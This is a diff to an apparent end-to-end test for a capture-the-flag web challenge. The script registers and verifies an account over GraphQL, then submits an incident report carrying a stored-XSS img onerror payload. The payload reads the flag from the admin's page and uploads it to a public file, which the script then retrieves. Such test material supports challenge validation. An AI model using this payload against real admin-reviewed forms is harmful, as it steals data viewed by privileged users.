@@ -1,10 +1,15 @@
 #!/usr/bin/env python3
+import json
 import os
 import time
 import uuid
+from pathlib import Path
+
 import requests
 
 BASE = os.environ.get("TARGET_URL", "http://blackout-ops-target:1337").rstrip("/")
+MANIFEST = Path("/opt/test/manifest.json")
+EXPECTED_FLAG = json.loads(MANIFEST.read_text(encoding="utf-8"))["flag"]
 session = requests.Session()
 
 def gql(query, variables=None):
@@ -27,6 +32,12 @@ user = gql(
 )["register"]
 assert user["verified"] is False
 
+lookup = gql(
+    "query($email:String!){user(email:$email){id email inviteCode verified}}",
+    {"email": email}
+)["user"]
+assert lookup["inviteCode"] == user["inviteCode"]
+
 login = gql(
     "mutation($email:String!,$password:String!){login(email:$email,password:$password){id verified}}",
     {"email": email, "password": password}
@@ -39,28 +50,32 @@ verified = gql(
 )["verifyAccount"]
 assert verified["verified"] is True
 
-proof_name = "admin-browser-" + uuid.uuid4().hex[:10] + ".jpg"
+proof_name = "web-flag-proof-" + uuid.uuid4().hex[:10] + ".jpg"
 details = (
-    f"""<img src=x onerror="(async()=>{{const data=new FormData();data.append('file',new Blob(['ADMIN_BROWSER_CANARY'],{{type:'image/jpeg'}}),'{proof_name}');await fetch('/upload',{{method:'POST',body:data}});location.href='/dashboard';}})()">"""
+    f"""<img src=x onerror="(async()=>{{const flag=document.querySelector('h4').textContent.trim();const data=new FormData();data.append('file',new Blob([flag],{{type:'image/jpeg'}}),'{proof_name}');await fetch('/upload',{{method:'POST',body:data}});location.href='/dashboard';}})()">"""
 )
 
 report = gql(
     "mutation($title:String!,$details:String!,$url:String){submitIncidentReport(title:$title,details:$details,evidenceUrl:$url){id status}}",
     {
-        "title": "Administrator review smoke test",
+        "title": "Administrator evidence review",
         "details": details,
         "url": "http://127.0.0.1:1337/admin"
     }
 )["submitIncidentReport"]
 assert report["status"] == "PENDING"
 
-deadline = time.time() + 45
+deadline = time.time() + 60
 while time.time() < deadline:
     response = requests.get(BASE + "/files/" + proof_name, timeout=10)
     if response.status_code == 200:
-        assert response.text == "ADMIN_BROWSER_CANARY", response.text
-        print("BLACKOUT OPS ADMIN-BROWSER STORED-XSS SMOKE PASS")
+        retrieved = response.text.strip()
+        assert retrieved == EXPECTED_FLAG, {
+            "expected": EXPECTED_FLAG,
+            "retrieved": retrieved
+        }
+        print("BLACKOUT OPS FULL WEB FLAG E2E PASS")
         raise SystemExit(0)
     time.sleep(1)
 
-raise SystemExit("Admin browser did not create the public proof file")
+raise SystemExit("Admin browser did not publish the Web Flag proof file")
